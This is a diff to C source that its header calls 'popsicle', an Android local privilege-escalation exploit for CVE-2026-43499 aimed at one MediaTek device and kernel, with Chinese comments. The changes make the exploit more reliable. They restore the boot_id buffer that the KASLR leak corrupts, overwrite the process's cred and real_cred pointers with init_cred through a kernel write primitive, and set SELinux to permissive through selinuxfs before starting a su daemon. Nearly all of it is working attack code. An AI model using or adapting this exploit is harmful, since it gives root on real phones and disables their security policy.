@@ -1,3 +1,11 @@
+/*
+ * 作者：酶游明 (Enzymeym)
+ * 酷安：Enzymeym
+ * 项目：popsicle - CVE-2026-43499 安卓本地提权漏洞利用
+ * 适配：T5M (dash) / MT6991 / Linux 6.6.118-android15
+ * 许可证：AGPL-3.0（GNU Affero General Public License v3），详见根目录 LICENSE
+ * 仅供安全研究与教育用途，禁止非法使用
+ */
 #include "common.h"
 
 uint32_t f_wait;
@@ -327,6 +335,59 @@ static int direct_trigger_write64(
   return 0;
 }
 
+/*
+ * SLIDE 阶段会把 boot_id 数据缓冲区当作 rb 树节点写坏（用于泄露 KASLR），
+ * 泄露后从不恢复，导致 /proc/sys/kernel/random/boot_id 永久变成内核指针
+ * 垃圾、随机表附近数据被破坏。这里在 exploit 前先保存原始 UUID，拿到
+ * root 后把 16 字节原样写回，消除该处持久性损坏。
+ */
+static unsigned char saved_boot_id[16];
+static int saved_boot_id_valid;
+
+static void save_boot_id(void) {
+  saved_boot_id_valid = direct_read_boot_id_raw(saved_boot_id);
+  if (saved_boot_id_valid) {
+    pr_success("saved pre-exploit boot_id="
+               "%02x%02x%02x%02x-%02x%02x-%02x%02x-%02x%02x-"
+               "%02x%02x%02x%02x%02x%02x\n",
+               saved_boot_id[0], saved_boot_id[1], saved_boot_id[2],
+               saved_boot_id[3], saved_boot_id[4], saved_boot_id[5],
+               saved_boot_id[6], saved_boot_id[7], saved_boot_id[8],
+               saved_boot_id[9], saved_boot_id[10], saved_boot_id[11],
+               saved_boot_id[12], saved_boot_id[13], saved_boot_id[14],
+               saved_boot_id[15]);
+  }
+}
+
+static int restore_boot_id(int *write_idx) {
+  if (!saved_boot_id_valid) {
+    pr_warning("restore boot_id skipped: not captured\n");
+    return 1;
+  }
+
+  uint64_t q0 = 0;
+  uint64_t q1 = 0;
+  memcpy(&q0, saved_boot_id, sizeof(q0));
+  memcpy(&q1, saved_boot_id + 8, sizeof(q1));
+  const uintptr_t b = SLIDE_RANDOM_BOOT_ID_DATA;
+
+  if (!direct_trigger_write64("restore_bootid_q0", b, q0, 1, write_idx)) {
+    pr_error("restore boot_id q0 failed\n");
+    return 0;
+  }
+  if (!direct_trigger_write64("restore_bootid_q1", b + 8, q1, 1, write_idx)) {
+    pr_error("restore boot_id q1 failed\n");
+    return 0;
+  }
+
+  unsigned char now[16] = {0};
+  int ok = direct_read_boot_id_raw(now) &&
+           memcmp(now, saved_boot_id, sizeof(now)) == 0;
+  pr_success("restore boot_id result ok=%d q0=%016llx q1=%016llx\n",
+             ok, (unsigned long long)q0, (unsigned long long)q1);
+  return ok;
+}
+
 static int direct_trigger_write64_followup(
     const char *name, uintptr_t target, uintptr_t value, int shape,
     uintptr_t followup_target, int *write_idx) {
@@ -352,58 +413,30 @@ static int direct_read_enforcing(void) {
   return -1;
 }
 
-static int direct_reload_selinux_policy(size_t *policy_size) {
-  int policy_fd = open("/sys/fs/selinux/policy", O_RDONLY | O_CLOEXEC);
-  if (policy_fd < 0) {
-    return 0;
+/*
+ * 通过 selinuxfs 正规地将 SELinux 置为 permissive（enforcing=0）。
+ *
+ * 不要用写原语直接改写 selinux_state 内核对象：Linux 6.6 的
+ * struct selinux_state 前两个字段是 initialized / enabled，
+ * enforcing 并不在 offset 0。直接覆盖会把 initialized/enabled
+ * 打坏，导致 SELinux 进入"半初始化"状态，新进程域转换全部失败，
+ * 表现为新启动的 App 无法完成 Framework 初始化而闪退。
+ */
+static int set_selinux_permissive(void) {
+  int fd = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
+  if (fd < 0) {
+    pr_warning("direct selinux enforce open failed errno=%d\n", errno);
+    return direct_read_enforcing();
   }
-  struct stat st;
-  if (fstat(policy_fd, &st) != 0 || st.st_size <= 0 ||
-      st.st_size > 32 * 1024 * 1024) {
-    close(policy_fd);
-    return 0;
-  }
-  size_t len = (size_t)st.st_size;
-  unsigned char *policy = malloc(len);
-  if (!policy) {
-    close(policy_fd);
-    return 0;
-  }
-  size_t done = 0;
-  while (done < len) {
-    ssize_t got = read(policy_fd, policy + done, len - done);
-    if (got < 0 && errno == EINTR) {
-      continue;
-    }
-    if (got <= 0) {
-      free(policy);
-      close(policy_fd);
-      return 0;
-    }
-    done += (size_t)got;
-  }
-  close(policy_fd);
-
-  int load_fd = open("/sys/fs/selinux/load", O_WRONLY | O_CLOEXEC);
-  if (load_fd < 0) {
-    free(policy);
-    return 0;
-  }
-  ssize_t wrote;
-  do {
-    wrote = write(load_fd, policy, len);
-  } while (wrote < 0 && errno == EINTR);
+  ssize_t n = write(fd, "0", 1);
   int saved_errno = errno;
-  close(load_fd);
-  free(policy);
+  close(fd);
   errno = saved_errno;
-  if (wrote != (ssize_t)len) {
-    return 0;
+  if (n != 1) {
+    pr_warning("direct selinux enforce write failed errno=%d\n", errno);
+    return direct_read_enforcing();
   }
-  if (policy_size) {
-    *policy_size = len;
-  }
-  return 1;
+  return direct_read_enforcing();
 }
 
 static int direct_run_id(void) {
@@ -545,15 +578,13 @@ static int run_direct_root_stage(void) {
              getuid(), getpid(), (unsigned long long)task);
 
   if (!direct_trigger_write64(
-          "install_real_cred", real_cred_slot, init_cred, 1, &write_idx)) {
-    pr_error("direct real_cred install failed\n");
+          "install_cred", cred_slot, init_cred, 1, &write_idx)) {
+    pr_error("direct cred install failed\n");
     return 0;
   }
-  uintptr_t selinux_target = canon_addr(SELINUX_ENFORCING);
-  if (!direct_trigger_write64_followup(
-          "install_cred_then_selinux_zero", cred_slot, init_cred, 1,
-          selinux_target, &write_idx)) {
-    pr_error("direct cred install failed\n");
+  if (!direct_trigger_write64(
+          "install_real_cred", real_cred_slot, init_cred, 1, &write_idx)) {
+    pr_error("direct real_cred install failed\n");
     return 0;
   }
 
@@ -562,17 +593,24 @@ static int run_direct_root_stage(void) {
     return 0;
   }
 
-  size_t policy_size = 0;
-  if (!direct_reload_selinux_policy(&policy_size)) {
-    return 0;
+  /*
+   * 写回被 SLIDE 破坏的 boot_id 数据缓冲区，消除 /proc/sys/kernel/random
+   * 表附近的持久性损坏。失败不致命，仅告警（与修复前行为一致）。
+   */
+  if (!restore_boot_id(&write_idx)) {
+    pr_warning("restore boot_id buffer failed; persistent corruption remains\n");
   }
-  int enforcing_after = direct_read_enforcing();
+
+  /*
+   * 获得 root 后通过 selinuxfs 正规进入 permissive。
+   * 不再直接改写 selinux_state，也不重载策略：那两者都会破坏
+   * SELinux 全局状态，导致新进程域转换失败、App 全部闪退。
+   */
+  int enforcing_after = set_selinux_permissive();
   pr_success("direct credential result uid=%u euid=%u gid=%u egid=%u "
-             "task=%016llx init_cred=%016zx selinux=%d->%d "
-             "policy_reload=%zu\n",
+             "task=%016llx init_cred=%016zx selinux=%d->%d\n",
              getuid(), geteuid(), getgid(), getegid(),
-             (unsigned long long)task, init_cred, enforcing, enforcing_after,
-             policy_size);
+             (unsigned long long)task, init_cred, enforcing, enforcing_after);
 
   int id_ok = direct_run_id();
   pid_t su_daemon_pid = -1;
@@ -602,6 +640,7 @@ int run_exploit(int argc, char **argv) {
   log_startup_context();
 
   pin_to_core(CORE);
+  save_boot_id();
   if (!slide_leak_kernel_base()) {
     pr_error("slide kaslr leak failed\n");
     return 1;
